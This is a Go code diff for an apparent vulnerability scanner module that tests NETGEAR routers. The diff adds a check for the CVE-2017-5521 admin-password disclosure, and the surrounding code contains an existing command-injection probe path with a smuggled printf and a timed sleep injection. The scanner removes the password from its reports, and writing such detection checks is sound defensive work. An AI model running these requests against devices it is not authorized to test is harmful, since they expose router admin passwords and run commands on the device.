@@ -19,12 +19,18 @@ func init() { engine.Register(Netgear{}) }
 const (
 	ruleNetgearCGI   = "app.netgear.cve-2016-6277"
 	ruleNetgearBoard = "app.netgear.cve-2016-1555"
+	ruleNetgearAdmin = "app.netgear.cve-2017-5521"
 )
 
 var (
-	// netgearRealm is the sign-in of NETGEAR's routers, naming the model.
-	netgearRealm = regexp.MustCompile(`(?i)Basic realm="(NETGEAR [^"]+)"`)
-	netgearTitle = regexp.MustCompile(`(?i)<title>\s*NETGEAR[^<]*</title>`)
+	// netgearRealm is the sign-in of NETGEAR's routers, naming the model
+	// (some leave it empty).
+	netgearRealm = regexp.MustCompile(`(?i)Basic realm="NETGEAR ([^"]*)"`)
+	// netgearID is the number the refused sign-in gives, and
+	// netgearRecovered the password recovery's last page.
+	netgearID        = regexp.MustCompile(`unauth\.cgi\?id=(\d+)`)
+	netgearRecovered = regexp.MustCompile(`(?is)Router Admin Password\s*</td>\s*<td[^>]*>\s*[^<\s]`)
+	netgearTitle     = regexp.MustCompile(`(?i)<title>\s*NETGEAR[^<]*</title>`)
 )
 
 // netgearPrintf starts the probe of CVE-2016-6277. The command's output is
@@ -47,21 +53,27 @@ const netgearPrintf = `/cgi-bin/;printf${IFS}HTTP\\0571.0\\040200\\040OK\\n\\n`
 //     access point when it succeeds. So the probe's value starts with the
 //     separator (nothing is written), sleeps, and fails; the digits are in
 //     a shell comment. Timed.
+//   - CVE-2017-5521 (R8500, R6400, R7000, R8000 and others): the last page
+//     of the password recovery shows the admin password to whoever has the
+//     number that a refused sign-in gives, without the questions before it.
+//     The password isn't kept. Where the owner has turned recovery on, the
+//     page asks the questions, and nothing is reported.
 //
-// Validated on the R7000 1.0.7.2 and the WNAP320 2.0.3 and 3.0.5.0 (fixed)
-// in test/labs/firmware.
+// Validated on the R7000 1.0.7.2, the WNAP320 2.0.3 and 3.0.5.0 (fixed),
+// and the R8500 1.0.2.26 and 1.0.2.100 (fixed) in test/labs/firmware.
 type Netgear struct{}
 
 func (Netgear) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.netgear",
-		Name: "NETGEAR router and access point command injection (CVE-2016-6277, CVE-2016-1555)",
+		Name: "NETGEAR router and access point command injection and password disclosure (CVE-2016-6277, CVE-2016-1555, CVE-2017-5521)",
 		Description: "On NETGEAR routers, has a command after /cgi-bin/; print the sum of two random numbers. On its " +
-			"access points, puts a sleep in the factory page's macAddress, timed, in a value that writes nothing to the device.",
+			"access points, puts a sleep in the factory page's macAddress, timed, in a value that writes nothing to the device. " +
+			"Asks routers for the last page of the password recovery, with the number a refused sign-in gives.",
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "netgear", "device", "cmdi", "rce"},
-		Rules:         []string{ruleNetgearCGI, ruleNetgearBoard},
+		Rules:         []string{ruleNetgearCGI, ruleNetgearBoard, ruleNetgearAdmin},
 	}
 }
 
@@ -73,6 +85,12 @@ func (Netgear) Run(ctx context.Context, env *engine.Env) error {
 	}
 	if !router && !titled {
 		return nil
+	}
+	if model != "" {
+		model = "NETGEAR " + model
+	}
+	if router {
+		netgearPassword(ctx, env)
 	}
 	netgearCGI(ctx, env, model)
 	if titled {
@@ -113,6 +131,40 @@ func netgearCGI(ctx context.Context, env *engine.Env, model string) {
 	env.Emit(finding.Finding{RuleID: ruleNetgearCGI, Confidence: finding.ConfidenceCertain,
 		Location: finding.Location{URL: env.Target.ResolveReference(&url.URL{Path: "/cgi-bin/"}).String(), Method: http.MethodGet,
 			Parameter: "path", ParameterIn: "path"}, Evidence: *ev})
+}
+
+func netgearPassword(ctx context.Context, env *engine.Env) {
+	// The number changes with each refusal, so another request in between
+	// (the scan's own) spoils it.
+	for range 3 {
+		refused, err := env.HTTP.Get(ctx, env.Target.ResolveReference(&url.URL{Path: "/"}).String())
+		if err != nil {
+			return
+		}
+		id := netgearID.FindSubmatch(refused.Body)
+		if id == nil {
+			return
+		}
+		u := env.Target.ResolveReference(&url.URL{Path: "/passwordrecovered.cgi", RawQuery: "id=" + string(id[1])}).String()
+		req, err := http.NewRequestWithContext(ctx, http.MethodPost, u, http.NoBody)
+		if err != nil {
+			return
+		}
+		ex, err := env.HTTP.Do(req)
+		if err != nil || !netgearRecovered.Match(ex.Body) {
+			continue
+		}
+		ev := ex.Evidence()
+		if ev.Response != nil {
+			ev.Response.Body = "" // the password: kept out of the report
+		}
+		ev.Data = map[string]string{"shown": "the password recovery's last page showed the router's admin password, with no sign-in and " +
+			"no question asked (it isn't kept)"}
+		env.Emit(finding.Finding{RuleID: ruleNetgearAdmin, Confidence: finding.ConfidenceCertain,
+			Location: finding.Location{URL: env.Target.ResolveReference(&url.URL{Path: "/passwordrecovered.cgi"}).String(), Method: http.MethodPost,
+				Parameter: "id", ParameterIn: "query"}, Evidence: ev})
+		return
+	}
 }
 
 func netgearBoard(ctx context.Context, env *engine.Env) {
